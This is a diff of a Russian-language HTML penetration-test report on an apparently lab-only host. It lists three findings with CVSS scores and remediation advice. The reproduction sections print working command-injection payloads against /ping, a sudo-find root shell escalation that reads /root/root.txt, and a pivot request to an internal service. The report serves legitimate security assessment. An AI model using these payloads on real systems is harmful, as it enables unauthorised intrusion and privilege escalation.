 <div class="table-wrap" role="region" aria-label="Чек-лист OWASP Top 10 2021" tabindex="0"><table class="data-table owasp-table"><caption>Чек-лист OWASP Top 10 2021</caption><thead><tr><th scope="col">Категория</th><th scope="col">Название</th><th scope="col">Количество</th><th scope="col">Статус</th><th scope="col">Распределение</th></tr></thead><tbody><tr><td data-label="Категория">A01</td><td data-label="Название">Нарушение контроля доступа</td><td data-label="Количество">1</td><td data-label="Статус"><span class="status-tag tested">Проверено</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="33%"><span style="width:33%"></span></span></td></tr><tr><td data-label="Категория">A02</td><td data-label="Название">Криптографические сбои</td><td data-label="Количество">0</td><td data-label="Статус"><span class="status-tag not-tested">not-tested</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Категория">A03</td><td data-label="Название">Внедрение вредоносного кода</td><td data-label="Количество">1</td><td data-label="Статус"><span class="status-tag tested">Проверено</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="33%"><span style="width:33%"></span></span></td></tr><tr><td data-label="Категория">A04</td><td data-label="Название">Небезопасный дизайн</td><td data-label="Количество">0</td><td data-label="Статус"><span class="status-tag not-tested">not-tested</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Категория">A05</td><td data-label="Название">Неправильная конфигурация безопасности</td><td data-label="Количество">1</td><td data-label="Статус"><span class="status-tag tested">Проверено</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="33%"><span style="width:33%"></span></span></td></tr><tr><td data-label="Категория">A06</td><td data-label="Название">Уязвимые и устаревшие компоненты</td><td data-label="Количество">0</td><td data-label="Статус"><span class="status-tag not-tested">not-tested</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Категория">A07</td><td data-label="Название">Сбои идентификации и аутентификации</td><td data-label="Количество">0</td><td data-label="Статус"><span class="status-tag not-tested">not-tested</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Категория">A08</td><td data-label="Название">Сбои целостности программного обеспечения и данных</td><td data-label="Количество">0</td><td data-label="Статус"><span class="status-tag not-tested">not-tested</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Категория">A09</td><td data-label="Название">Сбои мониторинга безопасности и журналирования</td><td data-label="Количество">0</td><td data-label="Статус"><span class="status-tag not-tested">not-tested</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Категория">A10</td><td data-label="Название">Подделка запросов на стороне сервера (SSRF)</td><td data-label="Количество">0</td><td data-label="Статус"><span class="status-tag not-tested">not-tested</span></td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr></tbody></table></div>
@@ -690,9 +739,10 @@ button.copy:hover{border-color:var(--accent)}
 <span class="bar" role="img" aria-label="A09 — Сбои мониторинга безопасности и журналирования: 0"><span style="width:0%"></span></span></div></div><div class="owasp-row"><div class="coverage-row">
 <span class="coverage-label">A10 — Подделка запросов на стороне сервера (SSRF)</span>
 <span class="coverage-value">0</span>
-<span class="bar" role="img" aria-label="A10 — Подделка запросов на стороне сервера (SSRF): 0"><span style="width:0%"></span></span></div></div><p class="tag">Категории без находок показаны с нулевым значением.</p>
+<span class="bar" role="img" aria-label="A10 — Подделка запросов на стороне сервера (SSRF): 0"><span style="width:0%"></span></span></div></div><p class="tag">Категория отмечается как проверенная только при наличии покрытия или находки; нулевое значение само по себе этого не означает.</p>
 <h3>PCI DSS v4.0 / ISO/IEC 27001:2022</h3><p>Подсказки по контролям PCI DSS и ISO/IEC 27001 построены только по меткам находок; они не являются подтверждением сертификации.</p><p class="tag">На находках не зафиксировано меток контролей PCI DSS или ISO 27001.</p>
-<p class="tag">Зафиксировано проверенных проверок WSTG: 3.</p>
+<p class="tag">Зафиксировано проверенных проверок WSTG: 3.</p></div>
+</details>
 </section>
 <section id="findings" class="report-section major">
 <h2>Находки</h2>
@@ -700,73 +750,115 @@ button.copy:hover{border-color:var(--accent)}
 <div class="badges"><span class="badge">Всего: 3</span><span class="badge ok">проверено: 3</span><span class="badge tone-critical">эксплуатировано: 0</span></div>
 <h3 id="findings-register">Реестр находок</h3>
 <p class="tag">Реестр упорядочен по критичности и оценке CVSS.</p><div class="table-wrap" role="region" aria-label="Реестр находок" tabindex="0"><table class="data-table findings-register"><caption>Реестр находок</caption><thead><tr><th scope="col">Идентификатор</th><th scope="col">Критичность</th><th scope="col">Оценка CVSS</th><th scope="col">Актив</th><th scope="col">Статус</th><th scope="col">Название</th></tr></thead><tbody><tr><td data-label="Идентификатор">F-01</td><td data-label="Критичность"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Критическая</span></td><td data-label="Оценка CVSS">9.8</td><td data-label="Актив">http://192.168.100.101:8081/ping</td><td data-label="Статус">Проверено</td><td data-label="Название">OS command injection in /ping?host= (unauthenticated RCE)</td></tr><tr><td data-label="Идентификатор">F-02</td><td data-label="Критичность"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>Высокая</span></td><td data-label="Оценка CVSS">7.8</td><td data-label="Актив">host entry (192.168.100.101)</td><td data-label="Статус">Проверено</td><td data-label="Название">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</td></tr><tr><td data-label="Идентификатор">F-03</td><td data-label="Критичность"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Средняя</span></td><td data-label="Оценка CVSS">4.9</td><td data-label="Актив">http://192.168.100.101:8081/ping (pivot host entry)</td><td data-label="Статус">Проверено</td><td data-label="Название">Internal service exposure via command-injection pivot to internal:8080</td></tr></tbody></table></div>
-<h3 id="findings-detail">Подробности находок</h3><article class="finding sev-critical" id="finding-nd_mwyze8zm0faaxk" aria-labelledby="finding-nd_mwyze8zm0faaxk-title">
+<h3 id="findings-detail">Подробности находок</h3><article class="finding sev-critical" id="finding-F-01" aria-labelledby="finding-F-01-title">
 <header class="finding-head">
 <p class="finding-id">F-01</p>
-<h3 id="finding-nd_mwyze8zm0faaxk-title">OS command injection in /ping?host= (unauthenticated RCE)</h3>
-<div class="badges"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Критическая</span><span class="badge">CVSS 9.8</span><span class="badge priority">P1</span><span class="badge status">Проверено</span></div>
+<h3 id="finding-F-01-title">OS command injection in /ping?host= (unauthenticated RCE)</h3>
+<div class="badges"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Критическая</span><span class="badge">CVSS 9.8</span><span class="badge confidence">Достоверность: 70%</span><span class="badge priority">P1</span><span class="badge status">Проверено</span></div>
 </header>
-<dl class="meta-grid"><div><dt>Актив</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Конечная точка</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Фаза</dt><dd>Анализ уязвимостей</dd></div><div><dt>Статус</dt><dd>Проверено</dd></div><div><dt>Приоритет устранения</dt><dd>P1 · 24 часа</dd></div><div><dt>Достоверность</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-78</dd></div><div><dt>OWASP Top 10</dt><dd>A03</dd></div><div><dt>WSTG</dt><dd>WSTG-INPV-12</dd></div><div class="mono"><dt>Запуск инструмента</dt><dd>run_mwyzdi6pmbw5yw</dd></div><div><dt>Связанные доказательства</dt><dd>2</dd></div><div><dt></dt><dd>Открыто</dd></div></dl>
-<details class="cvss-breakdown" open>
+<div class="finding-summary">
+<h4>Наблюдение</h4><p>The lab entry endpoint /ping passes the host parameter to a shell without sanitisation. Semicolon-chained commands execute as the web service user (uid=1000 support) on host &quot;entry&quot;. The root page even documents the parameter as &quot;executes &lt;value&gt; in a shell (COMMAND INJECTION)&quot;. Unauthenticated and network reachable.</p>
+<h4>Воздействие на бизнес</h4><p>Не зафиксировано</p>
+<h4>Рекомендации по устранению</h4><p>Never interpolate user input into a shell. Use an allow-list of hosts and a direct exec of the ping binary with argument arrays (no shell=True), or better an in-process ICMP/TCP check. Add authn/authz on the endpoint, disable the diagnostic in production, and log/alert on metacharacters.</p>
+<dl class="fact-list finding-facts" aria-label="Ключевые факты">
+<div><dt>Актив</dt><dd>http://192.168.100.101:8081/ping</dd></div>
+<div><dt>Достоверность</dt><dd>70%</dd></div>
+<div><dt>Связанные доказательства</dt><dd>2</dd></div>
+<div><dt>Приоритет устранения</dt><dd>P1 · 24 часа</dd></div>
+</dl>
+</div>
+<details class="finding-tech">
+<summary><span>Технические детали</span><span class="details-hint">Разбор CVSS, сопоставления, воспроизведение и ссылки</span></summary>
+<div class="finding-tech-body">
+<dl class="meta-grid"><div><dt>Актив</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Конечная точка</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Фаза</dt><dd>Анализ уязвимостей</dd></div><div><dt>Статус</dt><dd>Проверено</dd></div><div><dt>Приоритет устранения</dt><dd>P1 · 24 часа</dd></div><div><dt>Достоверность</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-78</dd></div><div><dt>OWASP Top 10</dt><dd>A03</dd></div><div><dt>WSTG</dt><dd>WSTG-INPV-12</dd></div><div class="mono"><dt>Запуск инструмента</dt><dd>run_mwyzdi6pmbw5yw</dd></div><div><dt>Связанные доказательства</dt><dd>2</dd></div><div><dt>Повторная проверка / закрытие</dt><dd>Открыто</dd></div></dl>
+
+<details class="cvss-breakdown">
 <summary>Разбор вектора CVSS <span class="tag">CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H</span></summary>
 <dl class="cvss-grid"><div><dt>Вектор атаки</dt><dd>Сеть <code>N</code></dd></div><div><dt>Сложность атаки</dt><dd>Низкая <code>L</code></dd></div><div><dt>Требуемые привилегии</dt><dd>Нет <code>N</code></dd></div><div><dt>Взаимодействие с пользователем</dt><dd>Нет <code>N</code></dd></div><div><dt>Область</dt><dd>Не изменяется <code>U</code></dd></div><div><dt>Конфиденциальность</dt><dd>Высокое <code>H</code></dd></div><div><dt>Целостность</dt><dd>Высокое <code>H</code></dd></div><div><dt>Доступность</dt><dd>Высокое <code>H</code></dd></div></dl>
 <p class="tag">Значения метрик декодированы из зафиксированного вектора CVSS v3.1. При отсутствии вектора метрики не выводятся.</p>
 </details>
-<h4>Наблюдение</h4><p>The lab entry endpoint /ping passes the host parameter to a shell without sanitisation. Semicolon-chained commands execute as the web service user (uid=1000 support) on host &quot;entry&quot;. The root page even documents the parameter as &quot;executes &lt;value&gt; in a shell (COMMAND INJECTION)&quot;. Unauthenticated and network reachable.</p>
-<h4>Воздействие на бизнес</h4><p>Не зафиксировано</p>
 <h4>Воспроизведение</h4><div class="evidence-block"><pre><code>$ curl -sS --get --data-urlencode host=127.0.0.1;id;hostname --max-time 15 http://192.168.100.101:8081/ping</code></pre>
 <pre><code>Request (curl): curl -sS --get --data-urlencode &#39;host=127.0.0.1;id;hostname&#39; http://192.168.100.101:8081/ping
 Response: exit=0 / uid=1000(support) gid=1000(support) groups=1000(support) / entry / [stderr] /bin/sh: 127.0.0.1: not found
 Evidence id ev_mwyzdidl_3sfs8voo83 (run_mwyzdi6pmbw5yw).</code></pre></div>
 <p class="tag">Запуск инструмента: run_mwyzdi6pmbw5yw · Код завершения: 0 · Цель: http://192.168.100.101:8081/ping</p>
-<h4>Рекомендации по устранению</h4><p>Never interpolate user input into a shell. Use an allow-list of hosts and a direct exec of the ping binary with argument arrays (no shell=True), or better an in-process ICMP/TCP check. Add authn/authz on the endpoint, disable the diagnostic in production, and log/alert on metacharacters.</p>
 
 <h4>Источники</h4><ul class="reference-list"><li><a href="https://cwe.mitre.org/data/definitions/78.html" rel="noreferrer noopener">CWE-78 — MITRE Common Weakness Enumeration</a></li><li><a href="https://owasp.org/Top10/A03_2021-Injection/" rel="noreferrer noopener">OWASP Top 10 A03:2021 — Внедрение вредоносного кода</a></li><li><a href="https://owasp.org/www-project-web-security-testing-guide/v42/" rel="noreferrer noopener">OWASP WSTG WSTG-INPV-12</a></li></ul>
+</div>
+</details>
 </article>
-<article class="finding sev-high" id="finding-nd_mwyzfk7s06tu9p" aria-labelledby="finding-nd_mwyzfk7s06tu9p-title">
+<article class="finding sev-high" id="finding-F-02" aria-labelledby="finding-F-02-title">
 <header class="finding-head">
 <p class="finding-id">F-02</p>
-<h3 id="finding-nd_mwyzfk7s06tu9p-title">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</h3>
-<div class="badges"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>Высокая</span><span class="badge">CVSS 7.8</span><span class="badge priority">P1</span><span class="badge status">Проверено</span></div>
+<h3 id="finding-F-02-title">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</h3>
+<div class="badges"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>Высокая</span><span class="badge">CVSS 7.8</span><span class="badge confidence">Достоверность: 70%</span><span class="badge priority">P1</span><span class="badge status">Проверено</span></div>
 </header>
-<dl class="meta-grid"><div><dt>Актив</dt><dd>host entry (192.168.100.101)</dd></div><div><dt>Конечная точка</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Фаза</dt><dd>Повышение привилегий</dd></div><div><dt>Статус</dt><dd>Проверено</dd></div><div><dt>Приоритет устранения</dt><dd>P1 · 7 дней</dd></div><div><dt>Достоверность</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-250</dd></div><div><dt>OWASP Top 10</dt><dd>A05</dd></div><div><dt>WSTG</dt><dd>WSTG-ATHN-02</dd></div><div class="mono"><dt>Запуск инструмента</dt><dd>run_mwyzfcahgyqyq6</dd></div><div><dt>Связанные доказательства</dt><dd>1</dd></div><div><dt></dt><dd>Открыто</dd></div></dl>
-<details class="cvss-breakdown" open>
+<div class="finding-summary">
+<h4>Наблюдение</h4><p>The support account (uid 1000) may run /usr/bin/find as root without a password: &quot;(root) NOPASSWD: /usr/bin/find&quot;. find supports -exec, so one permitted call spawns a root shell (/bin/sh -c &#39;id; cat /root/root.txt&#39;), yielding uid=0. Classic GTFOBins sudo abuse; the rule grants effective root to any code-running compromise of the web account.</p>
+<h4>Воздействие на бизнес</h4><p>Не зафиксировано</p>
+<h4>Рекомендации по устранению</h4><p>Remove the NOPASSWD find rule. Never allow interpreters or tools with -exec/editor escapes in sudoers; if a diagnostic is required, grant a tight wrapper script with fixed arguments. Enforce Cmnd_Alias allow-lists, log sudo, and monitor for GTFOBins patterns.</p>
+<dl class="fact-list finding-facts" aria-label="Ключевые факты">
+<div><dt>Актив</dt><dd>host entry (192.168.100.101)</dd></div>
+<div><dt>Достоверность</dt><dd>70%</dd></div>
+<div><dt>Связанные доказательства</dt><dd>1</dd></div>
+<div><dt>Приоритет устранения</dt><dd>P1 · 7 дней</dd></div>
+</dl>
+</div>
+<details class="finding-tech">
+<summary><span>Технические детали</span><span class="details-hint">Разбор CVSS, сопоставления, воспроизведение и ссылки</span></summary>
+<div class="finding-tech-body">
+<dl class="meta-grid"><div><dt>Актив</dt><dd>host entry (192.168.100.101)</dd></div><div><dt>Конечная точка</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Фаза</dt><dd>Повышение привилегий</dd></div><div><dt>Статус</dt><dd>Проверено</dd></div><div><dt>Приоритет устранения</dt><dd>P1 · 7 дней</dd></div><div><dt>Достоверность</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-250</dd></div><div><dt>OWASP Top 10</dt><dd>A05</dd></div><div><dt>WSTG</dt><dd>WSTG-ATHN-02</dd></div><div class="mono"><dt>Запуск инструмента</dt><dd>run_mwyzfcahgyqyq6</dd></div><div><dt>Связанные доказательства</dt><dd>1</dd></div><div><dt>Повторная проверка / закрытие</dt><dd>Открыто</dd></div></dl>
+
+<details class="cvss-breakdown">
 <summary>Разбор вектора CVSS <span class="tag">CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H</span></summary>
 <dl class="cvss-grid"><div><dt>Вектор атаки</dt><dd>Локально <code>L</code></dd></div><div><dt>Сложность атаки</dt><dd>Низкая <code>L</code></dd></div><div><dt>Требуемые привилегии</dt><dd>Низкие <code>L</code></dd></div><div><dt>Взаимодействие с пользователем</dt><dd>Нет <code>N</code></dd></div><div><dt>Область</dt><dd>Не изменяется <code>U</code></dd></div><div><dt>Конфиденциальность</dt><dd>Высокое <code>H</code></dd></div><div><dt>Целостность</dt><dd>Высокое <code>H</code></dd></div><div><dt>Доступность</dt><dd>Высокое <code>H</code></dd></div></dl>
 <p class="tag">Значения метрик декодированы из зафиксированного вектора CVSS v3.1. При отсутствии вектора метрики не выводятся.</p>
 </details>
-<h4>Наблюдение</h4><p>The support account (uid 1000) may run /usr/bin/find as root without a password: &quot;(root) NOPASSWD: /usr/bin/find&quot;. find supports -exec, so one permitted call spawns a root shell (/bin/sh -c &#39;id; cat /root/root.txt&#39;), yielding uid=0. Classic GTFOBins sudo abuse; the rule grants effective root to any code-running compromise of the web account.</p>
-<h4>Воздействие на бизнес</h4><p>Не зафиксировано</p>
 <h4>Воспроизведение</h4><div class="evidence-block"><pre><code>$ curl -sS --get --data-urlencode host=127.0.0.1;sudo -n /usr/bin/find . -maxdepth 0 -exec /bin/sh -c &#39;id; cat /root/root.txt&#39; \; --max-time 20 http://192.168.100.101:8081/ping</code></pre>
 <pre><code>sudo -n -l (run_mwyzewjgnj28b3): &quot;User support may run the following commands on entry: (root) NOPASSWD: /usr/bin/find&quot; (evidence ev_mwyzewt4_eesba50qgr).
 curl --get --data-urlencode &quot;host=127.0.0.1;sudo -n /usr/bin/find . -maxdepth 0 -exec /bin/sh -c &#39;id; cat /root/root.txt&#39; \;&quot; http://192.168.100.101:8081/ping (run_mwyzfcahgyqyq6)
 Response: uid=0(root) gid=0(root) ... / LAB{root_flag_entry_pwned} (evidence ev_mwyzfcho_mwoo5m09lq).</code></pre></div>
 <p class="tag">Запуск инструмента: run_mwyzfcahgyqyq6 · Код завершения: 0 · Цель: http://192.168.100.101:8081/ping</p>
-<h4>Рекомендации по устранению</h4><p>Remove the NOPASSWD find rule. Never allow interpreters or tools with -exec/editor escapes in sudoers; if a diagnostic is required, grant a tight wrapper script with fixed arguments. Enforce Cmnd_Alias allow-lists, log sudo, and monitor for GTFOBins patterns.</p>
 
 <h4>Источники</h4><ul class="reference-list"><li><a href="https://cwe.mitre.org/data/definitions/250.html" rel="noreferrer noopener">CWE-250 — MITRE Common Weakness Enumeration</a></li><li><a href="https://owasp.org/Top10/A05_2021-Security_Misconfiguration/" rel="noreferrer noopener">OWASP Top 10 A05:2021 — Неправильная конфигурация безопасности</a></li><li><a href="https://owasp.org/www-project-web-security-testing-guide/v42/" rel="noreferrer noopener">OWASP WSTG WSTG-ATHN-02</a></li></ul>
+</div>
+</details>
 </article>
-<article class="finding sev-medium" id="finding-nd_mwyzg3be176uvu" aria-labelledby="finding-nd_mwyzg3be176uvu-title">
+<article class="finding sev-medium" id="finding-F-03" aria-labelledby="finding-F-03-title">
 <header class="finding-head">
 <p class="finding-id">F-03</p>
-<h3 id="finding-nd_mwyzg3be176uvu-title">Internal service exposure via command-injection pivot to internal:8080</h3>
-<div class="badges"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Средняя</span><span class="badge">CVSS 4.9</span><span class="badge priority">P2</span><span class="badge status">Проверено</span></div>
+<h3 id="finding-F-03-title">Internal service exposure via command-injection pivot to internal:8080</h3>
+<div class="badges"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Средняя</span><span class="badge">CVSS 4.9</span><span class="badge confidence">Достоверность: 70%</span><span class="badge priority">P2</span><span class="badge status">Проверено</span></div>
 </header>
-<dl class="meta-grid"><div><dt>Актив</dt><dd>http://192.168.100.101:8081/ping (pivot host entry)</dd></div><div><dt>Конечная точка</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Фаза</dt><dd>Горизонтальное перемещение</dd></div><div><dt>Статус</dt><dd>Проверено</dd></div><div><dt>Приоритет устранения</dt><dd>P2 · 30 дней</dd></div><div><dt>Достоверность</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-441</dd></div><div><dt>OWASP Top 10</dt><dd>A01</dd></div><div><dt>WSTG</dt><dd>WSTG-CONF-01</dd></div><div class="mono"><dt>Запуск инструмента</dt><dd>run_mwyzfoputgm614</dd></div><div><dt>Связанные доказательства</dt><dd>1</dd></div><div><dt></dt><dd>Открыто</dd></div></dl>
-<details class="cvss-breakdown" open>
+<div class="finding-summary">
+<h4>Наблюдение</h4><p>The entry host resolves and can reach an internal-only service (internal:8080) that is not exposed externally. Once /ping gives command execution, the host becomes an unintended proxy: a single request reads http://internal:8080/flag, proving the flat network allows pivot from the DMZ entry into the internal segment. No perimeter control stops egress from the web host to internal services.</p>
+<h4>Воздействие на бизнес</h4><p>Не зафиксировано</p>
+<h4>Рекомендации по устранению</h4><p>Segment the lab/production network so DMZ entry hosts cannot initiate arbitrary connections to internal management/service networks (deny by default egress, explicit allow-lists). Require authentication on internal services, prefer mTLS, and remove diagnostic command execution endpoints entirely so a web compromise is not a network pivot.</p>
+<dl class="fact-list finding-facts" aria-label="Ключевые факты">
+<div><dt>Актив</dt><dd>http://192.168.100.101:8081/ping (pivot host entry)</dd></div>
+<div><dt>Достоверность</dt><dd>70%</dd></div>
+<div><dt>Связанные доказательства</dt><dd>1</dd></div>
+<div><dt>Приоритет устранения</dt><dd>P2 · 30 дней</dd></div>
+</dl>
+</div>
+<details class="finding-tech">
+<summary><span>Технические детали</span><span class="details-hint">Разбор CVSS, сопоставления, воспроизведение и ссылки</span></summary>
+<div class="finding-tech-body">
+<dl class="meta-grid"><div><dt>Актив</dt><dd>http://192.168.100.101:8081/ping (pivot host entry)</dd></div><div><dt>Конечная точка</dt><dd>http://192.168.100.101:8081/ping</dd></div><div><dt>Фаза</dt><dd>Горизонтальное перемещение</dd></div><div><dt>Статус</dt><dd>Проверено</dd></div><div><dt>Приоритет устранения</dt><dd>P2 · 30 дней</dd></div><div><dt>Достоверность</dt><dd>70%</dd></div><div><dt>CWE</dt><dd>CWE-441</dd></div><div><dt>OWASP Top 10</dt><dd>A01</dd></div><div><dt>WSTG</dt><dd>WSTG-CONF-01</dd></div><div class="mono"><dt>Запуск инструмента</dt><dd>run_mwyzfoputgm614</dd></div><div><dt>Связанные доказательства</dt><dd>1</dd></div><div><dt>Повторная проверка / закрытие</dt><dd>Открыто</dd></div></dl>
+
+<details class="cvss-breakdown">
 <summary>Разбор вектора CVSS <span class="tag">CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:U/C:H/I:N/A:N</span></summary>
 <dl class="cvss-grid"><div><dt>Вектор атаки</dt><dd>Сеть <code>N</code></dd></div><div><dt>Сложность атаки</dt><dd>Низкая <code>L</code></dd></div><div><dt>Требуемые привилегии</dt><dd>Высокие <code>H</code></dd></div><div><dt>Взаимодействие с пользователем</dt><dd>Нет <code>N</code></dd></div><div><dt>Область</dt><dd>Не изменяется <code>U</code></dd></div><div><dt>Конфиденциальность</dt><dd>Высокое <code>H</code></dd></div><div><dt>Целостность</dt><dd>Нет <code>N</code></dd></div><div><dt>Доступность</dt><dd>Нет <code>N</code></dd></div></dl>
 <p class="tag">Значения метрик декодированы из зафиксированного вектора CVSS v3.1. При отсутствии вектора метрики не выводятся.</p>
 </details>
-<h4>Наблюдение</h4><p>The entry host resolves and can reach an internal-only service (internal:8080) that is not exposed externally. Once /ping gives command execution, the host becomes an unintended proxy: a single request reads http://internal:8080/flag, proving the flat network allows pivot from the DMZ entry into the internal segment. No perimeter control stops egress from the web host to internal services.</p>
-<h4>Воздействие на бизнес</h4><p>Не зафиксировано</p>
 <h4>Воспроизведение</h4><div class="evidence-block"><pre><code>$ curl -sS --get --data-urlencode host=127.0.0.1;curl -sS --max-time 8 http://internal:8080/flag --max-time 20 http://192.168.100.101:8081/ping</code></pre>
 <pre><code>curl --get --data-urlencode &quot;host=127.0.0.1;curl -sS --max-time 8 http://internal:8080/flag&quot; http://192.168.100.101:8081/ping (run_mwyzfoputgm614)
 Response: exit=0 / LAB{internal_lateral_movement_flag} (evidence ev_mwyzfoww_tmhv9hae4u). Internal host not directly reachable from the assessment host.</code></pre></div>
 <p class="tag">Запуск инструмента: run_mwyzfoputgm614 · Код завершения: 0 · Цель: http://192.168.100.101:8081/ping</p>
-<h4>Рекомендации по устранению</h4><p>Segment the lab/production network so DMZ entry hosts cannot initiate arbitrary connections to internal management/service networks (deny by default egress, explicit allow-lists). Require authentication on internal services, prefer mTLS, and remove diagnostic command execution endpoints entirely so a web compromise is not a network pivot.</p>
 
 <h4>Источники</h4><ul class="reference-list"><li><a href="https://cwe.mitre.org/data/definitions/441.html" rel="noreferrer noopener">CWE-441 — MITRE Common Weakness Enumeration</a></li><li><a href="https://owasp.org/Top10/A01_2021-Broken_Access_Control/" rel="noreferrer noopener">OWASP Top 10 A01:2021 — Нарушение контроля доступа</a></li><li><a href="https://owasp.org/www-project-web-security-testing-guide/v42/" rel="noreferrer noopener">OWASP WSTG WSTG-CONF-01</a></li></ul>
+</div>
+</details>
 </article>
 <h3 id="remediation">План устранения и повторной проверки</h3>
 <p>Приоритеты и сроки ниже — рекомендуемые значения, рассчитанные по зафиксированной критичности. Они не являются согласованными с заказчиком SLA, если такие SLA не зафиксированы в проекте.</p>
@@ -789,61 +881,63 @@ Response: exit=0 / LAB{internal_lateral_movement_flag} (evidence ev_mwyzfoww_tmh
 <p>Закрытие определяется по зафиксированному статусу находки. Находка считается закрытой только при статусе «устранено», «валидировано», «закрыто» или «ложное срабатывание».</p>
 <div class="table-wrap" role="region" aria-label="Повторная проверка и закрытие" tabindex="0"><table class="data-table retest-table"><caption>Повторная проверка и закрытие</caption><thead><tr><th scope="col">Идентификатор</th><th scope="col">Название</th><th scope="col">Зафиксированный статус</th><th scope="col">Повторная проверка / закрытие</th><th scope="col">Связанные доказательства</th></tr></thead><tbody><tr><td data-label="Идентификатор">F-01</td><td data-label="Название">OS command injection in /ping?host= (unauthenticated RCE)</td><td data-label="Зафиксированный статус">Проверено</td><td data-label="Повторная проверка / закрытие">Открыто</td><td data-label="Связанные доказательства">2</td></tr><tr><td data-label="Идентификатор">F-02</td><td data-label="Название">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</td><td data-label="Зафиксированный статус">Проверено</td><td data-label="Повторная проверка / закрытие">Открыто</td><td data-label="Связанные доказательства">1</td></tr><tr><td data-label="Идентификатор">F-03</td><td data-label="Название">Internal service exposure via command-injection pivot to internal:8080</td><td data-label="Зафиксированный статус">Проверено</td><td data-label="Повторная проверка / закрытие">Открыто</td><td data-label="Связанные доказательства">1</td></tr></tbody></table></div>
 </section>
-<section id="evidence" class="report-section major">
+<section id="evidence" class="report-section major is-secondary">
 <h2>Реестр доказательств</h2>
-<p>В ходе работ собраны доказательства: записей — 10, общий размер — 10 KB. Имена файлов и хеши SHA-256 относятся к сохранённым артефактам в хранилище доказательств проекта.</p>
+<details class="section-details">
+<summary><span>Показать вспомогательный анализ</span><span class="details-hint"></span></summary>
+<div class="section-body"><p>В ходе работ собраны доказательства: записей — 10, общий размер — 10 KB. Имена файлов и хеши SHA-256 относятся к сохранённым артефактам в хранилище доказательств проекта.</p>
 <h3>Вывод инструментов и сканирований (9)</h3><div class="evidence-grid">
 <article class="evidence-card" data-evidence-id="ev_mwz0qays_wbj4lgy03h" id="evidence-ev_mwz0qays_wbj4lgy03h">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>nuclei on http://192.168.100.101:8081/ (exit 0)</h4></header>
-<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwz0qays_wbj4lgy03h</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Собрано</dt><dd>2026-11-27 13:29Z</dd></div><div><dt>Размер</dt><dd>2 KB</dd></div><div><dt>Связанные находки</dt><dd>&lt;a href=&quot;#finding-nd_mwz0qays7huu5k&quot;&gt;nd_mwz0qays7huu5k&lt;/a&gt;</dd></div><div class="mono"><dt>Файл</dt><dd>nuclei-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
+<dl class="meta-grid"><div class="mono"><dt>Идентификатор</dt><dd>ev_mwz0qays_wbj4lgy03h</dd></div><div><dt>Цель</dt><dd>http://192.168.100.101:8081/</dd></div><div><dt>Собрано</dt><dd>2026-11-27 13:29Z</dd></div><div><dt>Размер</dt><dd>2 KB</dd></div><div><dt>Связанные находки</dt><dd>Нет</dd></div><div class="mono"><dt>Файл</dt><dd>nuclei-on-http-192-168-100-101-8081-exit-0.txt</dd></div></dl>
 <div class="hash-row"><span class="hash-label">SHA-256</span><code class="hash">c3cb42939e01282c4659803b1026687e297baaa8a8c59fdba9f7816b0762717b</code><button type="button" class="copy no-print" data-copy="c3cb42939e01282c4659803b1026687e297baaa8a8c59fdba9f7816b0762717b">Копировать хеш</button></div>
 
 </article>
 <article class="evidence-card" data-evidence-id="ev_mwyzg3ir_zfjgnv51rv" id="evidence-ev_mwyzg3ir_zfjgnv51rv">
 <header class="evidence-head"><span class="chip">Вывод инструмента</span><h4>curl on http://192.168.100.101:8081/ping (exit 0)</h4></header>
